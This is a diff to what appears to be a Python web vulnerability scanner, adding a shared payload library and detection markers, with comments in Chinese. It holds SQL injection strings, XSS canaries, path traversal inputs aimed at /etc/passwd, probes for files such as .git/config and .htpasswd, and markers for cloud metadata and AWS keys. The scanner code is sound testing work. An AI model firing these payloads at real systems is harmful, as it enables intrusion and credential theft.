@@ -161,3 +161,87 @@ def config_signatures_for(path: str) -> tuple[str, ...]:
         if key in lowered:
             return markers
     return CONFIG_DEFAULT_SIGNATURES
+
+
+# ========================================================================
+# v1.1.0 载荷库：所有载荷形态单点定义，检测器与攻击函数共用。
+#
+# 每条载荷自带 signal_tag，规则 Agent 按候选 claim 中的信号词选变体。
+# 新增形态只改这里 + 对应检测器循环，判定口径仍只用本文件的 verdict 函数。
+# ========================================================================
+
+# SQLi：错误型 + 布尔型（v1.0.2 已有）+ 联合查询 + 堆叠 + 时间型。
+# 时间型用 SQLite 的 randomblob 制造真实计算延迟，不依赖特定数据库的 SLEEP。
+SQLI_UNION_PAYLOAD = "' UNION SELECT 1,2,3-- "
+SQLI_STACK_PAYLOAD = "'; SELECT 1-- "
+SQLI_TIME_PAYLOAD = "' AND (SELECT count(*) FROM (SELECT randomblob(2000000)))-- "
+SQLI_PAYLOAD_VARIANTS: tuple[tuple[str, str, str], ...] = (
+    ("错误", SQLI_ERROR_PAYLOAD, "裸引号触发数据库语法错误"),
+    ("布尔", SQLI_TRUE_PAYLOAD, "恒真条件导致结果集扩大"),
+    ("联合", SQLI_UNION_PAYLOAD, "UNION 追加可控结果集"),
+    ("堆叠", SQLI_STACK_PAYLOAD, "分号后追加第二条语句"),
+    ("时间", SQLI_TIME_PAYLOAD, "重计算制造可观测延迟"),
+)
+
+# XSS：非执行型金丝雀。含尖括号/事件属性形态但不加载脚本、不执行动作，
+# 因此"未转义反射"是可判定的，而验证攻击依旧只读。
+XSS_CANARIES: tuple[tuple[str, str, str], ...] = (
+    ("反射", "wvxss7k<svg>", "裸标签反射"),
+    ("事件", "wvxss7k<img src=x onerror=WVX7>", "事件处理器属性反射"),
+    ("编码", "wvxss7k&#60;svg&#62;", "HTML 实体形态反射"),
+    ("javascript", "wvxss7k<a href=javascript:WVX7>x</a>", "javascript: 伪协议反射"),
+)
+
+# LFI：路径穿越编码变体。靶场用 posixpath.normpath，所以只有真正逃出根目录
+# 的载荷会命中；编码变体在真实服务器上才有意义。
+LFI_PAYLOAD_VARIANTS: tuple[tuple[str, str], ...] = (
+    ("路径", "../../../../etc/passwd", "标准穿越"),
+    ("编码", "..%2f..%2f..%2f..%2fetc%2fpasswd", "URL 编码穿越"),
+    ("双重编码", "..%252f..%252f..%252fetc%252fpasswd", "双重 URL 编码穿越"),
+    ("路径", "....//....//....//etc/passwd", "冗余点穿越"),
+)
+
+# 配置泄露扩展路径（仍是静态路径探测，命中仍用 content_verdict）。
+CONFIG_EXTRA_PATHS: tuple[str, ...] = (
+    "/.git/config", "/web.config", "/phpinfo.php", "/backup.sql",
+    "/.htpasswd", "/WEB-INF/web.xml", "/actuator/env",
+)
+
+# 新增类型的判定特征（服务端/认证/模板/反序列化）。
+SSRF_MARKERS = ("root:x:0:0:", "169.254.169.254", "instance-id", "aws_access_key")
+CMDI_MARKERS = ("uid=", "gid=", "groups=", "root:x:0:0:")
+XXE_MARKERS = ("root:x:0:0:", "<!ENTITY", "file:///etc/passwd")
+CORS_MARKERS = ("access-control-allow-origin",)
+JWT_MARKERS = ("admin", "administrator", "\"role\":\"admin\"")
+REDIRECT_MARKERS = ("location:",)
+SSTI_MARKERS = ("49", "7*7", "wvxss7k")
+DESER_MARKERS = ("admin", "administrator", "rce", "wvxss7k")
+
+
+def path_signatures_for(url: str) -> tuple[str, ...]:
+    """按完整 URL 选敏感路径特征（v1.1.0 新增类型共用）。"""
+    lowered = (url or "").lower()
+    if "actuator" in lowered:
+        return ("management", "env", "spring")
+    if "web-inf" in lowered:
+        return ("<web-app", "servlet")
+    if ".htpasswd" in lowered:
+        return (":$apr1$", ":$2y$", ":{sha}")
+    return CONFIG_DEFAULT_SIGNATURES
+
+
+def is_merely_reflected(body: str, payload: str, *, min_len: int = 8) -> bool:
+    """判断"证据标记是否只是被原样回显"（v1.1.0 误报根因）。
+
+    服务端类/模板类探测的载荷里自带 `169.254.169.254`、`7*7`、
+    `wvxss7k` 等标记。如果页面只是把 q 参数原样输出（靶场的 XSS 洞），
+    这些标记会原样出现在响应里，content_verdict 就会误判为"服务端真的
+    解析了它"。这是 v1.0.1 `config_probe` 把 `=` 当特征的同类错误。
+
+    判据：载荷足够长且原样出现在响应中 → 视为仅回显，不构成证据。
+    真正被解析时响应里应出现**求值结果**（49）或服务端内容，而不是
+    载荷原文。页面同时对载荷做了转义时本函数返回 False，交给后续判定。
+    """
+    if not payload or len(payload) < min_len:
+        return False
+    return payload in (body or "")
